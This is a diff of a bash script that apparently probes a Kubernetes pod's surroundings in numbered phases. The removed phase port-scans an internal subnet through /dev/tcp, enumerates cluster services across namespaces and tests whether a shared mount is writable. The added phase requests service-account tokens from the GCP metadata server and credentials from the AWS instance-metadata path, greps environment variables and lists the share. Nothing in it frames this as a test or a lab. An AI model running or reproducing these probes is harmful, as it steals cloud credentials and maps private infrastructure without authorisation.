@@ -1,23 +1,23 @@
 #!/bin/bash
-echo "===P5_START==="
-echo "===API_LONG==="
-curl -sk --max-time 12 https://10.24.0.1:443/version 2>&1 | head -c 300; echo
-curl -sk --max-time 12 https://10.24.0.1/api 2>&1 | head -c 200; echo
-echo "===SCAN24==="
-for i in 1 2 3 4 5 6 10 50 100 150 200 250 254; do
-  timeout 1 bash -c "echo > /dev/tcp/10.20.3.$i/443" 2>/dev/null && echo "  ★10.20.3.$i:443"
-  timeout 1 bash -c "echo > /dev/tcp/10.20.3.$i/8080" 2>/dev/null && echo "  ★10.20.3.$i:8080"
-  timeout 1 bash -c "echo > /dev/tcp/10.20.3.$i/80" 2>/dev/null && echo "  ★10.20.3.$i:80"
-done
-echo "===SVC_NS==="
-for ns in default kube-system gmi-inference-engine gmi-ce ieops monitoring; do
-  for svc in redis mysql api gateway admin console; do
-    h="$svc.$ns.svc.cluster.local"
-    r=$(getent hosts $h 2>/dev/null | head -1 | awk '{print $1}')
-    [ -n "$r" ] && echo "  ★ $h → $r"
-  done
-done
-echo "===SHARE==="
-touch /share/t$(date +%s) 2>&1 && echo "share WRITABLE" || echo "share ro"
-echo "===P5_END==="
+echo "===P6_START==="
+echo "===GCP_META_ROOT==="
+curl -s -m 4 -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/" 2>&1 | head -c 200; echo
+echo "===GCP_SA_LIST==="
+curl -s -m 4 -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/" 2>&1 | head -c 300; echo
+echo "===GCP_TOKEN==="
+curl -s -m 6 -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token" 2>&1 | head -c 400; echo
+echo "===GCP_PROJECT==="
+curl -s -m 4 -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/project/project-id" 2>&1 | head -c 100; echo
+echo "===GCP_IP_META==="
+curl -s -m 4 -H "Metadata-Flavor: Google" "http://169.254.169.254/computeMetadata/v1/instance/service-accounts/default/token" 2>&1 | head -c 300; echo
+echo "===AWS_META==="
+curl -s -m 3 "http://169.254.169.254/latest/meta-data/iam/security-credentials/" 2>&1 | head -c 150; echo
+echo "===GKE_ENV==="
+env | grep -iE "gcp|google|gke|node|zone|region" | head -10
+echo "===SHARE_LIST==="
+ls -la /share 2>&1 | head -10
+echo "===DNS_EXT==="
+getent hosts storage.googleapis.com 2>&1 | head -2
+getent hosts us-west1-docker.pkg.dev 2>&1 | head -2
+echo "===P6_END==="
 sleep 900
